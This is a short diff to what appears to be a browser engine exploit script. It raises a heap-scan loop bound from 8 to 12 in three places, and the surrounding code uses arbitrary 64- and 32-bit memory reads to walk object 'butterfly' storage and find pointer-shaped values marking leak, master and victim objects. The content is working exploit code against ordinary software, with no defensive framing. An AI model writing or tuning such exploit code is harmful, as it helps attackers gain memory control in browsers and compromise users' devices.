@@ -610,7 +610,7 @@ function run(){
                 var bfly398=RW.read64(cell398+8n);
                 if(!ptrish398(bfly398)){ plog("X1408S-WORKER-WALK","stop=butterfly=0x"+bfly398.toString(16)); return; }
                 var wLeak=0n,wMaster=0n,wVictim=0n;
-                for(var k=1;k<=8;k++){
+                for(var k=1;k<=12;k++){
                   var val=RW.read64(bfly398-BigInt(8*k));
                   if(!ptrish398(val)) continue;
                   var inl=RW.read64(val+0x10n), len=RW.read32(val+0x18n)>>>0;
@@ -738,7 +738,7 @@ function run(){
                     var bfly=RW.read64(cell+8n);
                     var wL=0n,wM=0n,wV=0n;
                     var ptrish=function(v){ var hi=v>>32n,lo=v&0xffffffffn; return hi>0n&&hi<0x10000n&&(lo&7n)===0n; };
-                    for(var kk=1;kk<=8;kk++){
+                    for(var kk=1;kk<=12;kk++){
                       var val=RW.read64(bfly-BigInt(8*kk));
                       if(!ptrish(val)) continue;
                       var inl=RW.read64(val+0x10n), len=RW.read32(val+0x18n)>>>0;
@@ -786,7 +786,7 @@ function run(){
                     var bfly=RW.read64(cell+8n);
                     var wL=0n,wM=0n,wV=0n;
                     var ptrish=function(v){ var hi=v>>32n,lo=v&0xffffffffn; return hi>0n&&hi<0x10000n&&(lo&7n)===0n; };
-                    for(var kk=1;kk<=8;kk++){
+                    for(var kk=1;kk<=12;kk++){
                       var val=RW.read64(bfly-BigInt(8*kk));
                       if(!ptrish(val)) continue;
                       var inl=RW.read64(val+0x10n), len=RW.read32(val+0x18n)>>>0;
